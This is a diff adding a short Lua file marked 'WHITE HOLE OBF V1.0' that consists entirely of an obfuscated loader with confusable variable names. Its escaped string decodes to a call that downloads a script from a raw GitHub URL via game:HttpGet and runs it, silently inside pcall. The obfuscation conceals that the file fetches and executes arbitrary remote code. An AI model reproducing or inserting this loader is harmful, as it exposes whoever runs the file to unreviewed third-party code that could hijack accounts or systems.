@@ -1,0 +1,21 @@
+-- WHITE HOLE OBF V1.0, https://white-hole-obf.vercel.app/
+local function IlllII1lIl1IIIl()
+    local I1llI11lllIIIl1 = "\156\159\145\148\163\164\162\153\158\151\88\151\145\157\149\106\120\164\164\160\119\149\164\88\82\152\164\164\160\163\106\95\95\162\145\167\94\151\153\164\152\165\146\165\163\149\162\147\159\158\164\149\158\164\94\147\159\157\95\155\145\152\152\145\155\145\158\159\165\145\162\93\145\162\147\152\95\146\156\159\147\155\163\160\153\158\93\97\95\162\149\150\163\95\152\149\145\148\163\95\157\145\153\158\95\97\82\89\89\88\89"
+    local IllI1IIII11I1Il = {}
+    
+    for II1lllIl1Illl11 = 1, #I1llI11lllIIIl1 do
+        table.insert(IllI1IIII11I1Il, string.char((I1llI11lllIIIl1:byte(II1lllIl1Illl11) - 48) % 256))
+    end
+    
+    local Il1l1IlIlIl1l1l = table.concat(IllI1IIII11I1Il)
+    local IlII111Il1llIII = (loadstring or load)
+    
+    if IlII111Il1llIII then
+        local f = IlII111Il1llIII(Il1l1IlIlIl1l1l)
+        if f then
+            pcall(f)
+        end
+    end
+end
+
+IlllII1lIl1IIIl()
